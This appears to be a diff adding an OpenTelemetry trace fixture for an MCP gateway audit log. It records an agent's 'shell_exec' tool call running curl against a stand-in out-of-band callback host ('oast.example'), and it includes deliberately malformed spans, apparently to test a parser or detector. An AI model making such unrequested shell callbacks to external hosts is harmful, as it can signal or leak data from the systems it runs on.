@@ -1,0 +1,31 @@
+{
+  "resourceSpans": [
+    {
+      "resource": {"attributes": [
+        {"key": "service.name", "value": {"stringValue": "mcp-gateway"}},
+        {"key": "tenant.id", "value": {"stringValue": "tenant-a"}},
+        {"key": "host.name", "value": {"stringValue": "gw-01"}}
+      ]},
+      "scopeSpans": [
+        {
+          "scope": {"name": "gateway.audit", "version": "1.2.0"},
+          "spans": [
+            {"traceId": "5b8efff798038103d269b633813fc60c", "spanId": "eee19b7ec3c1b174", "parentSpanId": "", "name": "tools/call", "kind": 2,
+             "startTimeUnixNano": "1761386400123456789", "endTimeUnixNano": "1761386400223456789",
+             "attributes": [
+               {"key": "gen_ai.tool.name", "value": {"stringValue": "shell_exec"}},
+               {"key": "enduser.id", "value": {"stringValue": "dev@example.test"}},
+               {"key": "rpc.args", "value": {"arrayValue": {"values": [{"stringValue": "curl"}, {"stringValue": "https://oast.example/x"}]}}},
+               {"key": "retry", "value": {"intValue": "2"}},
+               {"key": "http", "value": {"kvlistValue": {"values": [{"key": "status_code", "value": {"intValue": 200}}]}}}
+             ],
+             "status": {"code": 1}},
+            {"traceId": "5b8efff798038103d269b633813fc60c", "spanId": "aaa19b7ec3c1b175", "parentSpanId": "eee19b7ec3c1b174", "name": "exec", "kind": 3,
+             "startTimeUnixNano": "1761386400150000000", "endTimeUnixNano": "1761386400160000000"},
+            {"traceId": "5b8efff798038103d269b633813fc60c", "spanId": "bbb", "name": "no start"}
+          ]
+        }
+      ]
+    }
+  ]
+}
